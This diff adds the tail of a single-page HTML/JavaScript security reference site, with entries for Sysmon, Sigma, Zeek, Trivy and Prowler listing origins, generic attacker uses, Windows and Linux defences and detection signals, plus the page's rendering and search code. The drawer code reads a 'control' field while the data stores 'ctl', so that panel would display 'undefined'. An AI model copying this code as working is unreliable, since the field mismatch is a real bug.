+ ]},
+ {t:"Detection & defence",i:[
+  {n:"Sysmon",tag:"Windows telemetry for process, network and registry.",plat:"Win",diff:"Medium",
+   origin:"Mark Russinovich wrote Sysmon in 2014 after joining Microsoft, adding kernel-level visibility.",
+   how:"A driver reports process creation with hashes and lineage, network connections, image loads and registry changes.",
+   attack:["Attackers try to blind or disable it","Abuse signed LOLBins it still records"],
+   win:["Deploy with a tuned configuration","Ship to a SIEM and alert on high-value IDs","Tamper protection on"],
+   lin:["Use auditd plus eBPF for equivalents","Equivalent rules in audit.rules","Ship auditd to a collector"],
+   det:["Event 1 with suspicious parent chains","Event 8 remote thread injection","Event 22 odd DNS"],
+   ctl:"Reviewed config under version control, deployed by GPO."},
+  {n:"Sigma",tag:"Vendor-neutral detection rule format.",plat:"Cross",diff:"Medium",
+   origin:"Florian Roth started Sigma in 2017 so detection logic could be written once and converted to any SIEM.",
+   how:"Rules describe sources, fields and conditions; pySigma converts them to Splunk, Elastic or Sentinel.",
+   attack:["Attackers map techniques to rules to find coverage gaps"],
+   win:["Adopt rules per technique, convert for your SIEM","Measure coverage against ATT&CK"],
+   lin:["Same, plus auditd and syslog backends","Map Linux rules to auditd keys"],
+   det:["The converted rules are the detection"],
+   ctl:"Rule pipeline with a test corpus and staging period."},
+  {n:"Zeek",tag:"Network monitor producing structured logs.",plat:"Cross",diff:"High",
+   origin:"Vern Paxson began Bro at LBNL in the 1990s; renamed Zeek in 2018.",
+   how:"It reassembles traffic and emits logs for connections, DNS, HTTP and TLS, plus scripted detections.",
+   attack:["Attackers hide inside TLS or blend with common protocols"],
+   win:["Deploy between segments","Alert on long connections and rare JA3","TLS inspection on egress"],
+   lin:["TAP placement at the perimeter","JA3 anomaly alerting","Log retention with integrity"],
+   det:["conn.log volume spikes","Rare JA3 fingerprints","DNS to newly registered domains"],
+   ctl:"Out-of-band TAP placement with immutable log shipping."},
+  {n:"Trivy",tag:"Container and dependency vulnerability scanner.",plat:"Cross",diff:"Low",
+   origin:"Aqua Security released Trivy in 2019 to make image scanning fast enough for CI.",
+   how:"It reads image layers, SBOMs and lockfiles, matching against vulnerability databases.",
+   attack:["Attackers target base images with stale packages"],
+   win:["Scan Windows container images in CI","Pin base image digests","Rebuild on base updates"],
+   lin:["Scan in CI and block on criticals","Distroless or slim base images","Automated rebuild pipeline"],
+   det:["CI scan reports"],
+   ctl:"Pinned digests and scheduled base image rebuilds."},
+  {n:"Prowler",tag:"Cloud misconfiguration auditing.",plat:"Cross",diff:"Medium",
+   origin:"Toni de la Fuente released Prowler in 2016 as an open source AWS security scanner.",
+   how:"It runs hundreds of checks against cloud APIs and reports against CIS and custom baselines.",
+   attack:["Attackers use it to find public buckets and open security groups"],
+   win:["Run on a schedule and gate on high findings","Block public storage by policy"],
+   lin:["Same, plus IaC scanning before apply","CIS baseline in the pipeline"],
+   det:["CloudTrail entries for the read-only API calls"],
+   ctl:"CI gate failing on any critical Prowler finding."}
+ ]}
+]}];
+
+const out=document.getElementById('out');
+const dw=document.getElementById('dw');
+const scrim=document.getElementById('scrim');
+const q=document.getElementById('q');
+const cnt=document.getElementById('cnt');
+const toast=document.getElementById('toast');
+
+const DIS='<div class="disc"><h4>Disclaimer</h4><p>I am not responsible if you use these tools. Every action is on you — anything you break, delete or get caught doing included. Confirm scope before pointing one at a live system.</p></div>';
+const esc=s=>String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+
+let n=0;
+D.forEach(s=>{
+  s.total=s.groups.reduce((a,g)=>a+g.i.length,0);
+  const el=document.getElementById('n-'+s.id);
+  if(el) el.textContent=s.total;
+  n+=s.total;
+});
+document.querySelectorAll('nav.side a').forEach(a=>{
+  a.addEventListener('click',()=>{
+    document.querySelectorAll('nav.side a').forEach(x=>x.classList.remove('act'));
+    a.classList.add('act');
+  });
+});
+
+function render(term){
+  const t=(term||'').toLowerCase().trim();
+  out.innerHTML='';
+  let shown=0;
+
+  D.forEach((sec,si)=>{
+    const secHit = !t || sec.n.toLowerCase().includes(t) || sec.lead.toLowerCase().includes(t);
+    const groups=sec.groups.map(g=>({
+      g, items:g.i.filter(it=>{
+        if(!t) return true;
+        return JSON.stringify(it).toLowerCase().includes(t);
+      })
+    })).filter(x=>x.items.length || (secHit && !t));
+
+    if(t && !groups.length) return;
+
+    const s=document.createElement('section');
+    s.id=sec.id;
+    s.innerHTML='<div class="sh"><span class="n">'+String(si+1).padStart(2,'0')+'</span><h2>'+esc(sec.n)+'</h2><span class="os">'+esc(sec.os)+'</span></div><p class="lead">'+esc(sec.lead)+'</p>';
+
+    groups.forEach(({g,items})=>{
+      const h=document.createElement('h3'); h.className='sub2'; h.textContent=g.t;
+      s.appendChild(h);
+      const gr=document.createElement('div'); gr.className='grid';
+
+      items.forEach(it=>{
+        shown++;
+        const b=document.createElement('button'); b.className='c'; b.type='button';
+        if(sec.id==='tools'){
+          b.innerHTML='<b>'+esc(it.n)+'</b><small>'+esc(it.tag)+'</small><span class="badge tool">'+esc(it.plat)+' · '+esc(it.diff)+'</span>';
+          b.onclick=()=>openTool(it);
+        } else {
+          const nm=it[0], desc=it[1], code=it[2], both=it[3];
+          b.innerHTML='<b>'+esc(nm)+'</b><small>'+esc(desc)+'</small><code>'+esc(code.split('\n')[0])+'</code>'+
+            '<span class="badge '+(both==='both'?'both':'only')+'">'+(both==='both'?'works the same on Linux, Windows &amp; macOS':'this platform only')+'</span>';
+          b.onclick=()=>openItem(it,sec);
+        }
+        gr.appendChild(b);
+      });
+      s.appendChild(gr);
+    });
+
+    if(sec.disc){ const d=document.createElement('div'); d.innerHTML=DIS; s.appendChild(d); }
+    out.appendChild(s);
+  });
+
+  cnt.textContent = t ? shown+' / '+n : '';
+  if(!shown){
+    const p=document.createElement('p');
+    p.style.cssText='color:var(--muted);font-size:13.5px;padding:24px 0';
+    p.textContent='Nothing matched. Try a shorter fragment, a command name or a language.';
+    out.appendChild(p);
+  }
+}
+
+function open(html){
+  dw.innerHTML=html; dw.classList.add('on'); scrim.classList.add('on'); dw.scrollTop=0;
+  document.body.style.overflow='hidden';
+}
+function close(){ dw.classList.remove('on'); scrim.classList.remove('on'); document.body.style.overflow=''; }
+scrim.onclick=close;
+document.addEventListener('keydown',e=>{
+  if(e.key==='Escape') close();
+  if(e.key==='/' && document.activeElement!==q){ e.preventDefault(); q.focus(); }
+});
+window.closeDrawer=close;
+
+function cp(text){
+  const b=document.createElement('button'); b.className='cp'; b.type='button'; b.textContent='copy';
+  b.onclick=async()=>{
+    try{ await navigator.clipboard.writeText(text); }
+    catch(err){
+      const ta=document.createElement('textarea'); ta.value=text;
+      document.body.appendChild(ta); ta.select(); document.execCommand('copy'); ta.remove();
+    }
+    b.textContent='copied'; b.classList.add('ok');
+    setTimeout(()=>{ b.textContent='copy'; b.classList.remove('ok'); },1300);
+  };
+  return b;
+}
+function put(sel,text){
+  const h=document.getElementById(sel);
+  const p=document.createElement('pre'), c=document.createElement('code');
+  c.textContent=text; p.appendChild(c);
+  h.appendChild(cp(text)); h.appendChild(p);
+}
+
+function openItem(it,sec){
+  const nm=it[0], desc=it[1], code=it[2], both=it[3], hist=it[4];
+  open('<div class="dh"><h2>'+esc(nm)+'</h2><button class="x" type="button" onclick="closeDrawer()">×</button></div>'+
+   '<div class="db">'+
+   '<div class="bl"><h4>Platform</h4><p>'+esc(sec.n)+(both==='both'?' — works the same on Linux, Windows and macOS.':' — this platform only.')+'</p></div>'+
+   '<div class="bl"><h4>What it does</h4><p>'+esc(desc)+'</p></div>'+
+   (hist?'<div class="bl"><h4>Notes</h4><p>'+esc(hist)+'</p></div>':'')+
+   '<div class="bl"><h4>Syntax</h4><div id="c1"></div></div>'+
+   '<p style="font-size:11.5px;color:var(--muted);margin:0">Verify flags with the manual — syntax drifts between versions.</p>'+
+   '</div>');
+  put('c1',code);
+}
+
+function openTool(it){
+  const li=a=>'<ul>'+a.map(x=>'<li>'+esc(x)+'</li>').join('')+'</ul>';
+  open('<div class="dh"><h2>'+esc(it.n)+'</h2><button class="x" type="button" onclick="closeDrawer()">×</button></div>'+
+   '<div class="db">'+
+   '<div style="margin-bottom:14px"><span class="badge tool">'+esc(it.plat)+' · '+esc(it.diff)+'</span></div>'+
+   '<div class="bl"><h4>What it is</h4><p>'+esc(it.tag)+'</p></div>'+
+   '<div class="bl"><h4>Where it came from</h4><p>'+esc(it.origin)+'</p></div>'+
+   '<div class="bl"><h4>How it works</h4><p>'+esc(it.how)+'</p></div>'+
+   '<div class="bl"><h4>Attack playbook</h4>'+li(it.attack)+'</div>'+
+   '<div class="duo">'+
+     '<div class="bl g"><h4>Defend on Windows</h4>'+li(it.win)+'</div>'+
+     '<div class="bl g"><h4>Defend on Linux</h4>'+li(it.lin)+'</div>'+
+   '</div>'+
+   '<div class="bl w"><h4>Detection signals</h4>'+li(it.det)+'</div>'+
+   '<div class="bl"><h4>Control to implement</h4><p>'+esc(it.control)+'</p></div>'+
+   DIS+'</div>');
+}
+
+q.addEventListener('input',()=>render(q.value));
+render('');
+
+document.getElementById('copysrc').onclick=async()=>{
+  const css=document.getElementById('css').textContent;
+  const js=document.getElementById('js').textContent;
+  const body=document.body.innerHTML.replace(/<div class="scrim"[\s\S]*?<\/aside>/,'');
+  const html='<!DOCTYPE html>\n<html lang="en">\n<head>\n<meta charset="utf-8">\n<meta name="viewport" content="width=device-width,initial-scale=1">\n<title>Commands and languages, by platform</title>\n<meta name="description" content="Command and language reference split by operating system, plus security tooling with Windows and Linux defence for each.">\n<style>\n'+css+'\n</style>\n</head>\n<body>\n'+body+'<div class="scrim" id="scrim"></div>\n<aside class="dw" id="dw" role="dialog" aria-modal="true"></aside>\n<div class="toast" id="toast"></div>\n<script>\n'+js+'\n<\/script>\n</body>\n</html>';
+  try{ await navigator.clipboard.writeText(html); toast.textContent='Full page source copied — paste into index.html'; }
+  catch(e){ toast.textContent='Clipboard blocked; select-all and copy manually'; }
+  toast.classList.add('on'); setTimeout(()=>toast.classList.remove('on'),2400);
+};
+</script>
+</body>
+</html>
